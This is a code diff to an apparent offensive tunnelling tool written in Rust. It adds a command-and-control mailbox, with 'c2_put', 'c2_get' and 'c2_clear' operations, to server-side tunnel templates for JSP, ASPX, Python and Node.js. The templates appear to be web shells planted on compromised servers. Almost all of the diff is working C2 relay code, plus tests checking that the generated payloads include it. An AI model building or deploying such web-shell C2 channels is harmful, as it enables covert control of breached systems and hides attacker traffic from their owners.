@@ -92,7 +92,12 @@ static final String TOKEN_HASH = "__TOKEN_HASH__";
 static final int MAX_FRAME = 16384;
 static final int INIT_WIN = 262144;
 static final int MAX_PUSH = 1048576;
+static final int MBOX_MAX_MESSAGES = 64;
+static final int MBOX_MAX_BYTES = 1048576;
+static final int MBOX_MAX_MESSAGE = 262144;
+static final int MBOX_TTL_SECS = 300;
 static final Object QLOCK = new Object();
+static final Object MAILLOCK = new Object();
 static final byte[] EMPTY = new byte[0];
 
 static String qBase() {
@@ -157,6 +162,86 @@ static byte[] takeQueue(String base) {
         } finally {
             if (raf != null) try { raf.close(); } catch (Exception e) {}
         }
+    }
+}
+static class DswMailMsg {
+    long id;
+    long ts;
+    String data;
+    DswMailMsg(long id, long ts, String data) {
+        this.id = id;
+        this.ts = ts;
+        this.data = data;
+    }
+}
+static class DswMailState {
+    long next = 1;
+    List<DswMailMsg> msgs = new ArrayList<DswMailMsg>();
+}
+static DswMailState dswMailLoad(String base) {
+    DswMailState state = new DswMailState();
+    File file = new File(base + ".mailbox");
+    if (!file.isFile()) return state;
+    BufferedReader br = null;
+    try {
+        br = new BufferedReader(new InputStreamReader(new FileInputStream(file), StandardCharsets.UTF_8));
+        String line;
+        boolean first = true;
+        List<DswMailMsg> raw = new ArrayList<DswMailMsg>();
+        while ((line = br.readLine()) != null) {
+            if (first) {
+                first = false;
+                try { state.next = Math.max(1L, Long.parseLong(line.trim())); }
+                catch (Exception e) { state.next = 1L; }
+                continue;
+            }
+            if (line.isEmpty()) continue;
+            String[] parts = line.split("\\|", -1);
+            if (parts.length != 3) continue;
+            try {
+                raw.add(new DswMailMsg(Long.parseLong(parts[0]), Long.parseLong(parts[1]), parts[2]));
+            } catch (Exception e) {}
+        }
+        long now = System.currentTimeMillis() / 1000L;
+        long bytes = 0;
+        for (int i = 0; i < raw.size(); i++) {
+            DswMailMsg m = raw.get(i);
+            if (now - m.ts > MBOX_TTL_SECS) continue;
+            state.msgs.add(m);
+            bytes += ((long) m.data.length() * 3L) / 4L;
+        }
+        while (state.msgs.size() > MBOX_MAX_MESSAGES || bytes > MBOX_MAX_BYTES) {
+            DswMailMsg old = state.msgs.remove(0);
+            bytes -= ((long) old.data.length() * 3L) / 4L;
+        }
+    } catch (Exception e) {
+    } finally {
+        if (br != null) try { br.close(); } catch (Exception e) {}
+    }
+    return state;
+}
+static boolean dswMailSave(String base, DswMailState state) {
+    File tmp = new File(base + ".mailbox.tmp");
+    File target = new File(base + ".mailbox");
+    FileOutputStream fos = null;
+    try {
+        StringBuilder sb = new StringBuilder();
+        sb.append(state.next).append('\n');
+        for (int i = 0; i < state.msgs.size(); i++) {
+            DswMailMsg m = state.msgs.get(i);
+            sb.append(m.id).append('|').append(m.ts).append('|').append(m.data).append('\n');
+        }
+        fos = new FileOutputStream(tmp);
+        fos.write(sb.toString().getBytes(StandardCharsets.UTF_8));
+        fos.flush();
+        fos.close();
+        fos = null;
+        if (target.exists()) target.delete();
+        return tmp.renameTo(target);
+    } catch (Exception e) {
+        return false;
+    } finally {
+        if (fos != null) try { fos.close(); } catch (Exception e) {}
     }
 }
 static int readI32(byte[] b, int off) {
@@ -371,7 +456,101 @@ if (op.equals("destroy")) {
         new File(base).delete();
         new File(base + ".stop").delete();
     }
+    synchronized (MAILLOCK) {
+        new File(base + ".mailbox").delete();
+        new File(base + ".mailbox.tmp").delete();
+        new File(base + ".mailbox.lock").delete();
+    }
     out.print("{\"ok\":true}");
+    return;
+}
+if (op.equals("c2_put")) {
+    response.setContentType("application/json");
+    if (!"POST".equalsIgnoreCase(request.getMethod())) {
+        out.print("{\"ok\":false,\"error\":\"POST required\"}");
+        return;
+    }
+    ByteArrayOutputStream bos = new ByteArrayOutputStream();
+    InputStream in = request.getInputStream();
+    byte[] buf = new byte[8192];
+    int n;
+    boolean tooLarge = false;
+    try {
+        while ((n = in.read(buf)) > 0) {
+            if (bos.size() + n > MBOX_MAX_MESSAGE) { tooLarge = true; break; }
+            bos.write(buf, 0, n);
+        }
+    } catch (Exception e) {}
+    if (tooLarge) {
+        out.print("{\"ok\":false,\"error\":\"too large\"}");
+        return;
+    }
+    byte[] body = bos.toByteArray();
+    if (body.length == 0) {
+        out.print("{\"ok\":false,\"error\":\"empty message\"}");
+        return;
+    }
+    synchronized (MAILLOCK) {
+        DswMailState state = dswMailLoad(base);
+        long id = state.next;
+        state.next = id + 1;
+        state.msgs.add(new DswMailMsg(id, System.currentTimeMillis() / 1000L,
+                Base64.getEncoder().encodeToString(body)));
+        long bytes = 0;
+        for (int i = 0; i < state.msgs.size(); i++) {
+            bytes += ((long) state.msgs.get(i).data.length() * 3L) / 4L;
+        }
+        while (state.msgs.size() > MBOX_MAX_MESSAGES || bytes > MBOX_MAX_BYTES) {
+            DswMailMsg old = state.msgs.remove(0);
+            bytes -= ((long) old.data.length() * 3L) / 4L;
+        }
+        boolean ok = dswMailSave(base, state);
+        out.print("{\"ok\":" + ok + ",\"id\":" + id + ",\"count\":" + state.msgs.size() + "}");
+    }
+    return;
+}
+if (op.equals("c2_get")) {
+    response.setContentType("application/json");
+    long after = 0;
+    try {
+        String v = request.getParameter("after");
+        if (v != null) after = Math.max(0L, Long.parseLong(v.trim()));
+    } catch (Exception e) {}
+    int limit = 16;
+    try {
+        String v = request.getParameter("limit");
+        if (v != null) limit = Integer.parseInt(v.trim());
+    } catch (Exception e) {}
+    if (limit < 1) limit = 1;
+    if (limit > 64) limit = 64;
+    synchronized (MAILLOCK) {
+        DswMailState state = dswMailLoad(base);
+        dswMailSave(base, state);
+        StringBuilder sb = new StringBuilder();
+        sb.append("{\"ok\":true,\"messages\":[");
+        int sent = 0;
+        for (int i = 0; i < state.msgs.size(); i++) {
+            DswMailMsg m = state.msgs.get(i);
+            if (m.id <= after) continue;
+            if (sent >= limit) break;
+            if (sent > 0) sb.append(',');
+            sb.append("{\"id\":").append(m.id).append(",\"data\":\"")
+              .append(jsonEsc(m.data)).append("\"}");
+            sent++;
+        }
+        sb.append("],\"next\":").append(state.next).append("}");
+        out.print(sb.toString());
+    }
+    return;
+}
+if (op.equals("c2_clear")) {
+    response.setContentType("application/json");
+    synchronized (MAILLOCK) {
+        DswMailState state = dswMailLoad(base);
+        state.msgs.clear();
+        boolean ok = dswMailSave(base, state);
+        out.print("{\"ok\":" + ok + "}");
+    }
     return;
 }
 if (!op.equals("pull")) {
@@ -510,7 +689,12 @@ static readonly string TOKEN_HASH = "__TOKEN_HASH__";
 const int DSW_MAX_FRAME = 16384;
 const int DSW_INIT_WIN = 262144;
 const int DSW_MAX_PUSH = 1048576;
+const int DSW_MBOX_MAX_MESSAGES = 64;
+const int DSW_MBOX_MAX_BYTES = 1048576;
+const int DSW_MBOX_MAX_MESSAGE = 262144;
+const int DSW_MBOX_TTL_SECS = 300;
 static readonly object DswQLock = new object();
+static readonly object DswMailLock = new object();
 
 static string DswQBase() {
     return Path.Combine(Path.GetTempPath(), "dsw_t_" + TOKEN_HASH.Substring(0, 24));
@@ -551,6 +735,76 @@ static byte[] DswTakeQueue(string basePath) {
             return data;
         } catch (Exception) { return new byte[0]; }
     }
+}
+class DswMailMsg {
+    public long Id;
+    public long Ts;
+    public string Data;
+    public DswMailMsg(long id, long ts, string data) { Id = id; Ts = ts; Data = data; }
+}
+class DswMailState {
+    public long Next = 1;
+    public List<DswMailMsg> Msgs = new List<DswMailMsg>();
+}
+static long DswNowSecs() {
+    return (long)(DateTime.UtcNow - new DateTime(1970, 1, 1, 0, 0, 0, DateTimeKind.Utc)).TotalSeconds;
+}
+static DswMailState DswMailLoad(string basePath) {
+    DswMailState state = new DswMailState();
+    try {
+        string file = basePath + ".mailbox";
+        if (!File.Exists(file)) return state;
+        string[] lines = File.ReadAllLines(file, Encoding.UTF8);
+        bool first = true;
+        List<DswMailMsg> raw = new List<DswMailMsg>();
+        for (int i = 0; i < lines.Length; i++) {
+            string line = lines[i];
+            if (first) {
+                first = false;
+                long parsed;
+                if (long.TryParse(line.Trim(), out parsed) && parsed >= 1) state.Next = parsed;
+                continue;
+            }
+            if (line.Length == 0) continue;
+            string[] parts = line.Split(new char[] { '|' }, 3);
+            if (parts.Length != 3) continue;
+            long id;
+            long ts;
+            if (long.TryParse(parts[0], out id) && long.TryParse(parts[1], out ts)) {
+                raw.Add(new DswMailMsg(id, ts, parts[2]));
+            }
+        }
+        long now = DswNowSecs();
+        long bytes = 0;
+        for (int i = 0; i < raw.Count; i++) {
+            DswMailMsg m = raw[i];
+            if (now - m.Ts > DSW_MBOX_TTL_SECS) continue;
+            state.Msgs.Add(m);
+            bytes += ((long)m.Data.Length * 3L) / 4L;
+        }
+        while (state.Msgs.Count > DSW_MBOX_MAX_MESSAGES || bytes > DSW_MBOX_MAX_BYTES) {
+            DswMailMsg old = state.Msgs[0];
+            state.Msgs.RemoveAt(0);
+            bytes -= ((long)old.Data.Length * 3L) / 4L;
+        }
+    } catch (Exception) {}
+    return state;
+}
+static bool DswMailSave(string basePath, DswMailState state) {
+    string tmp = basePath + ".mailbox.tmp";
+    string target = basePath + ".mailbox";
+    try {
+        StringBuilder sb = new StringBuilder();
+        sb.Append(state.Next).Append('\n');
+        for (int i = 0; i < state.Msgs.Count; i++) {
+            DswMailMsg m = state.Msgs[i];
+            sb.Append(m.Id).Append('|').Append(m.Ts).Append('|').Append(m.Data).Append('\n');
+        }
+        File.WriteAllText(tmp, sb.ToString(), new UTF8Encoding(false));
+        if (File.Exists(target)) File.Delete(target);
+        File.Move(tmp, target);
+        return true;
+    } catch (Exception) { return false; }
 }
 static int DswReadI32(byte[] b, int off) {
     return ((b[off] & 255) << 24) | ((b[off + 1] & 255) << 16)
@@ -756,7 +1010,94 @@ void DswProcess() {
             try { if (File.Exists(basePath)) File.Delete(basePath); } catch (Exception) {}
             try { if (File.Exists(basePath + ".stop")) File.Delete(basePath + ".stop"); } catch (Exception) {}
         }
+        lock (DswMailLock) {
+            try { if (File.Exists(basePath + ".mailbox")) File.Delete(basePath + ".mailbox"); } catch (Exception) {}
+            try { if (File.Exists(basePath + ".mailbox.tmp")) File.Delete(basePath + ".mailbox.tmp"); } catch (Exception) {}
+            try { if (File.Exists(basePath + ".mailbox.lock")) File.Delete(basePath + ".mailbox.lock"); } catch (Exception) {}
+        }
         Response.Write("{\"ok\":true}");
+        return;
+    }
+    if (op == "c2_put") {
+        Response.ContentType = "application/json";
+        if (!"POST".Equals(Request.HttpMethod, StringComparison.OrdinalIgnoreCase)) {
+            Response.Write("{\"ok\":false,\"error\":\"POST required\"}");
+            return;
+        }
+        MemoryStream ms = new MemoryStream();
+        byte[] rbuf = new byte[8192];
+        int n;
+        bool tooLarge = false;
+        while ((n = Request.InputStream.Read(rbuf, 0, rbuf.Length)) > 0) {
+            if (ms.Length + n > DSW_MBOX_MAX_MESSAGE) { tooLarge = true; break; }
+            ms.Write(rbuf, 0, n);
+        }
+        if (tooLarge) {
+            Response.Write("{\"ok\":false,\"error\":\"too large\"}");
+            return;
+        }
+        byte[] body = ms.ToArray();
+        if (body.Length == 0) {
+            Response.Write("{\"ok\":false,\"error\":\"empty message\"}");
+            return;
+        }
+        lock (DswMailLock) {
+            DswMailState state = DswMailLoad(basePath);
+            long id = state.Next;
+            state.Next = id + 1;
+            state.Msgs.Add(new DswMailMsg(id, DswNowSecs(), Convert.ToBase64String(body)));
+            long bytes = 0;
+            for (int i = 0; i < state.Msgs.Count; i++) {
+                bytes += ((long)state.Msgs[i].Data.Length * 3L) / 4L;
+            }
+            while (state.Msgs.Count > DSW_MBOX_MAX_MESSAGES || bytes > DSW_MBOX_MAX_BYTES) {
+                DswMailMsg old = state.Msgs[0];
+                state.Msgs.RemoveAt(0);
+                bytes -= ((long)old.Data.Length * 3L) / 4L;
+            }
+            bool ok = DswMailSave(basePath, state);
+            Response.Write("{\"ok\":" + (ok ? "true" : "false") + ",\"id\":" + id + ",\"count\":" + state.Msgs.Count + "}");
+        }
+        return;
+    }
+    if (op == "c2_get") {
+        Response.ContentType = "application/json";
+        long after = 0;
+        long parsedAfter;
+        if (long.TryParse(Request.QueryString["after"], out parsedAfter) && parsedAfter > 0) after = parsedAfter;
+        int limit = 16;
+        int parsedLimit;
+        if (int.TryParse(Request.QueryString["limit"], out parsedLimit)) limit = parsedLimit;
+        if (limit < 1) limit = 1;
+        if (limit > 64) limit = 64;
+        lock (DswMailLock) {
+            DswMailState state = DswMailLoad(basePath);
+            DswMailSave(basePath, state);
+            StringBuilder sb = new StringBuilder();
+            sb.Append("{\"ok\":true,\"messages\":[");
+            int sent = 0;
+            for (int i = 0; i < state.Msgs.Count; i++) {
+                DswMailMsg m = state.Msgs[i];
+                if (m.Id <= after) continue;
+                if (sent >= limit) break;
+                if (sent > 0) sb.Append(',');
+                sb.Append("{\"id\":").Append(m.Id).Append(",\"data\":\"")
+                  .Append(DswJsonStr(m.Data)).Append("\"}");
+                sent++;
+            }
+            sb.Append("],\"next\":").Append(state.Next).Append("}");
+            Response.Write(sb.ToString());
+        }
+        return;
+    }
+    if (op == "c2_clear") {
+        Response.ContentType = "application/json";
+        lock (DswMailLock) {
+            DswMailState state = DswMailLoad(basePath);
+            state.Msgs.Clear();
+            bool ok = DswMailSave(basePath, state);
+            Response.Write("{\"ok\":" + (ok ? "true" : "false") + "}");
+        }
         return;
     }
     if (op != "pull") {
@@ -902,7 +1243,7 @@ void DswProcess() {
 </script><% DswProcess(); %>"###;
 
 const PYTHON_TUNNEL_TEMPLATE: &str = r###"#!/usr/bin/env python3
-import sys, os, json, time, socket, select, struct, hashlib, hmac, tempfile, ipaddress, fcntl
+import sys, os, json, time, socket, select, struct, hashlib, hmac, tempfile, ipaddress, fcntl, base64
 from urllib.parse import parse_qs
 
 HASH = "__TOKEN_HASH__"
@@ -910,6 +1251,13 @@ MAX_FRAME = 16384
 INIT_WIN = 262144
 QUEUE = os.path.join(tempfile.gettempdir(), "dsw_t_" + HASH[:24])
 STOP = QUEUE + ".stop"
+MBOX = QUEUE + ".mailbox"
+MBOX_TMP = MBOX + ".tmp"
+MBOX_LOCK = MBOX + ".lock"
+MBOX_MAX_MESSAGES = 64
+MBOX_MAX_BYTES = 1048576
+MBOX_MAX_MESSAGE = 262144
+MBOX_TTL_SECS = 300
 
 def q_write(data):
     try:
@@ -936,6 +1284,139 @@ def q_take():
             return data
     except OSError:
         return b""
+
+def c2_load():
+    try:
+        with open(MBOX, "r", encoding="utf-8") as f:
+            raw = f.read()
+    except OSError:
+        raw = ""
+    next_id = 1
+    msgs = []
+    if raw:
+        try:
+            state = json.loads(raw)
+        except Exception:
+            state = None
+        if isinstance(state, dict):
+            try:
+                next_id = max(1, int(state.get("next", 1)))
+            except Exception:
+                next_id = 1
+            items = state.get("messages")
+            if isinstance(items, list):
+                for item in items:
+                    if not isinstance(item, dict):
+                        continue
+                    try:
+                        mid = int(item.get("id"))
+                        ts = int(item.get("ts"))
+                    except Exception:
+                        continue
+                    data = item.get("data")
+                    if not isinstance(data, str):
+                        continue
+                    msgs.append({"id": mid, "ts": ts, "data": data})
+    now = int(time.time())
+    kept = []
+    total = 0
+    for item in msgs:
+        if now - item["ts"] > MBOX_TTL_SECS:
+            continue
+        kept.append(item)
+        total += (len(item["data"]) * 3) // 4
+    while len(kept) > MBOX_MAX_MESSAGES or total > MBOX_MAX_BYTES:
+        old = kept.pop(0)
+        total -= (len(old["data"]) * 3) // 4
+    return next_id, kept
+
+def c2_save(next_id, msgs):
+    try:
+        with open(MBOX_TMP, "w", encoding="utf-8") as f:
+            json.dump({"next": next_id, "messages": msgs}, f, separators=(",", ":"))
+            f.flush()
+            os.fsync(f.fileno())
+        os.replace(MBOX_TMP, MBOX)
+        return True
+    except OSError:
+        return False
+
+def c2_with_lock(fn):
+    try:
+        with open(MBOX_LOCK, "a+b") as lock_file:
+            fcntl.flock(lock_file, fcntl.LOCK_EX)
+            try:
+                return fn()
+            finally:
+                fcntl.flock(lock_file, fcntl.LOCK_UN)
+    except OSError:
+        return None
+
+def do_c2_put():
+    data = read_body()
+    if not data:
+        send_json({"ok": False, "error": "empty message"})
+        return
+    if len(data) > MBOX_MAX_MESSAGE:
+        send_json({"ok": False, "error": "too large"})
+        return
+    def mutate():
+        next_id, msgs = c2_load()
+        mid = next_id
+        next_id += 1
+        msgs.append({
+            "id": mid,
+            "ts": int(time.time()),
+            "data": base64.b64encode(data).decode("ascii"),
+        })
+        total = sum((len(m["data"]) * 3) // 4 for m in msgs)
+        while len(msgs) > MBOX_MAX_MESSAGES or total > MBOX_MAX_BYTES:
+            old = msgs.pop(0)
+            total -= (len(old["data"]) * 3) // 4
+        ok = c2_save(next_id, msgs)
+        return {"ok": ok, "id": mid, "count": len(msgs)}
+    result = c2_with_lock(mutate)
+    if result is None:
+        send_json({"ok": False, "error": "lock failed"})
+    else:
+        send_json(result)
+
+def do_c2_get(params):
+    try:
+        after = int(params.get("after", ["0"])[0])
+    except ValueError:
+        after = 0
+    after = max(0, after)
+    try:
+        limit = int(params.get("limit", ["16"])[0])
+    except ValueError:
+        limit = 16
+    limit = max(1, min(64, limit))
+    def read_and_prune():
+        next_id, msgs = c2_load()
+        c2_save(next_id, msgs)
+        out = []
+        for item in msgs:
+            if item["id"] > after:
+                out.append({"id": item["id"], "data": item["data"]})
+                if len(out) >= limit:
+                    break
+        return {"ok": True, "messages": out, "next": next_id}
+    result = c2_with_lock(read_and_prune)
+    if result is None:
+        send_json({"ok": False, "error": "lock failed"})
+    else:
+        send_json(result)
+
+def do_c2_clear():
+    def clear():
+        next_id, _ = c2_load()
+        return {"ok": c2_save(next_id, [])}
+    result = c2_with_lock(clear)
+    if result is None:
+        send_json({"ok": False, "error": "lock failed"})
+    else:
+        send_json(result)
 
 def headers(ctype, status=None):
     hdr = ""
@@ -1193,12 +1674,21 @@ def main():
             pass
         send_json({"ok": True})
     elif op == "destroy":
-        for path in (QUEUE, STOP):
+        for path in (QUEUE, STOP, MBOX, MBOX_TMP, MBOX_LOCK):
             try:
                 os.unlink(path)
             except OSError:
                 pass
         send_json({"ok": True})
+    elif op == "c2_put":
+        if method != "POST":
+            send_json({"ok": False, "error": "POST required"})
+        else:
+            do_c2_put()
+    elif op == "c2_get":
+        do_c2_get(params)
+    elif op == "c2_clear":
+        do_c2_clear()
     elif op == "pull":
         do_pull(params)
     else:
@@ -1229,6 +1719,12 @@ const MAX_PUSH = 1048576;
 const QUEUE = path.join(os.tmpdir(), "dsw_t_" + HASH.slice(0, 24));
 const STOP = QUEUE + ".stop";
 const LOCK = QUEUE + ".lock";
+const MBOX = QUEUE + ".mailbox";
+const MBOX_TMP = QUEUE + ".mailbox.tmp";
+const MBOX_MAX_MESSAGES = 64;
+const MBOX_MAX_BYTES = 1048576;
+const MBOX_MAX_MESSAGE = 262144;
+const MBOX_TTL_SECS = 300;
 
 function sleep(ms) { return new Promise((resolve) => setTimeout(resolve, ms)); }
 function syncSleep(ms) {
@@ -1253,6 +1749,93 @@ function qTake() {
     try { data = fs.readFileSync(QUEUE); } catch (e) {}
     try { fs.truncateSync(QUEUE, 0); } catch (e) {}
     return data;
+  });
+}
+function c2Load() {
+  let raw = "";
+  try { raw = fs.readFileSync(MBOX, "utf8"); } catch (e) {}
+  let next = 1;
+  let msgs = [];
+  if (raw) {
+    try {
+      const state = JSON.parse(raw);
+      if (state && typeof state === "object") {
+        if (typeof state.next === "number" && Number.isFinite(state.next) && state.next >= 1) {
+          next = Math.floor(state.next);
+        }
+        if (Array.isArray(state.messages)) {
+          for (const item of state.messages) {
+            if (!item || typeof item !== "object") continue;
+            if (!Number.isFinite(item.id) || !Number.isFinite(item.ts) || typeof item.data !== "string") continue;
+            msgs.push({ id: Math.floor(item.id), ts: Math.floor(item.ts), data: item.data });
+          }
+        }
+      }
+    } catch (e) {}
+  }
+  const now = Math.floor(Date.now() / 1000);
+  const kept = [];
+  let total = 0;
+  for (const item of msgs) {
+    if (now - item.ts > MBOX_TTL_SECS) continue;
+    kept.push(item);
+    total += Math.floor((item.data.length * 3) / 4);
+  }
+  while (kept.length > MBOX_MAX_MESSAGES || total > MBOX_MAX_BYTES) {
+    const old = kept.shift();
+    total -= Math.floor((old.data.length * 3) / 4);
+  }
+  return { next, msgs: kept };
+}
+function c2Save(state) {
+  try {
+    const payload = JSON.stringify({ next: state.next, messages: state.msgs });
+    fs.writeFileSync(MBOX_TMP, payload, "utf8");
+    try { fs.renameSync(MBOX_TMP, MBOX); }
+    catch (e) {
+      try { fs.unlinkSync(MBOX); } catch (_) {}
+      fs.renameSync(MBOX_TMP, MBOX);
+    }
+    return true;
+  } catch (e) { return false; }
+}
+function c2Put(body) {
+  return withLock(() => {
+    const state = c2Load();
+    const id = state.next;
+    state.msgs.push({
+      id,
+      ts: Math.floor(Date.now() / 1000),
+      data: body.toString("base64"),
+    });
+    let total = 0;
+    for (const item of state.msgs) total += Math.floor((item.data.length * 3) / 4);
+    while (state.msgs.length > MBOX_MAX_MESSAGES || total > MBOX_MAX_BYTES) {
+      const old = state.msgs.shift();
+      total -= Math.floor((old.data.length * 3) / 4);
+    }
+    const ok = c2Save({ next: id + 1, msgs: state.msgs });
+    return { ok, id, count: state.msgs.length };
+  });
+}
+function c2Get(after, limit) {
+  return withLock(() => {
+    const state = c2Load();
+    c2Save(state);
+    const messages = [];
+    for (const item of state.msgs) {
+      if (item.id > after) {
+        messages.push({ id: item.id, data: item.data });
+        if (messages.length >= limit) break;
+      }
+    }
+    return { ok: true, messages, next: state.next };
+  });
+}
+function c2Clear() {
+  return withLock(() => {
+    const state = c2Load();
+    return { ok: c2Save({ next: state.next, msgs: [] }) };
   });
 }
 function enc(tid, typ, sid, seq, payload) {
@@ -1901,9 +2484,48 @@ async function handle(method, params, token, readBody, out, wsAvailable) {
     for (const sess of Array.from(WS_SESSIONS.values())) {
       try { sess.cleanup(); } catch (e) {}
     }
-    for (const p of [QUEUE, STOP]) { try { fs.rmSync(p, { force: true }); } catch (e) {} }
+    for (const p of [QUEUE, STOP, MBOX, MBOX_TMP]) { try { fs.rmSync(p, { force: true }); } catch (e) {} }
     try { fs.rmdirSync(LOCK); } catch (e) {}
     sendJson(out, { ok: true });
+    return;
+  }
+  if (op === "c2_put") {
+    if (method !== "POST") {
+      sendJson(out, { ok: false, error: "POST required" });
+      return;
+    }
+    const body = await readBody();
+    if (body.length === 0) {
+      sendJson(out, { ok: false, error: "empty message" });
+      return;
+    }
+    if (body.length > MBOX_MAX_MESSAGE) {
+      sendJson(out, { ok: false, error: "too large" });
+      return;
+    }
+    let result;
+    try { result = c2Put(body); }
+    catch (e) { result = { ok: false, error: "lock failed" }; }
+    sendJson(out, result);
+    return;
+  }
+  if (op === "c2_get") {
+    let after = parseInt(params.get("after") || "0", 10);
+    if (!Number.isFinite(after) || after < 0) after = 0;
+    let limit = parseInt(params.get("limit") || "16", 10);
+    if (!Number.isFinite(limit)) limit = 16;
+    limit = Math.max(1, Math.min(64, limit));
+    let result;
+    try { result = c2Get(after, limit); }
+    catch (e) { result = { ok: false, error: "lock failed" }; }
+    sendJson(out, result);
+    return;
+  }
+  if (op === "c2_clear") {
+    let result;
+    try { result = c2Clear(); }
+    catch (e) { result = { ok: false, error: "lock failed" }; }
+    sendJson(out, result);
     return;
   }
   if (op === "pull") {
@@ -2041,6 +2663,12 @@ mod tests {
             assert!(payload.contains("probe_stream"));
             assert!(payload.contains("DSW_PROBE:0"));
             assert!(payload.contains("persistent daemon unavailable"));
+            assert!(payload.contains("c2_put"));
+            assert!(payload.contains("c2_get"));
+            assert!(payload.contains("c2_clear"));
+            assert!(payload.contains("empty message"));
+            assert!(payload.contains("too large"));
+            assert!(payload.contains("MAX_MESSAGE"));
         }
         assert!(build_payload(TunnelRuntime::Php, &hash).is_none());
         let jsp = build_payload(TunnelRuntime::Jsp, &hash).unwrap();
